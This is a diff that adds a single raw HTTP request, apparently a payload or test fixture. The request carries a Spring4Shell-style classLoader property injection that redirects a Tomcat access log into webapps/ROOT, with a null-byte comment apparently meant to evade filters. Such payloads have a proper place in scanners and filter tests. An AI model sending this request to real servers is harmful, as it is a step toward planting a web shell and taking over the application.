@@ -1,0 +1,4 @@
+GET /a?file=/*%00*/class.module.classLoader.resources.context.parent.pipeline.first.directory%3Dwebapps/ROOT HTTP/1.1
+Host: demo.example.com
+Connection: close
+
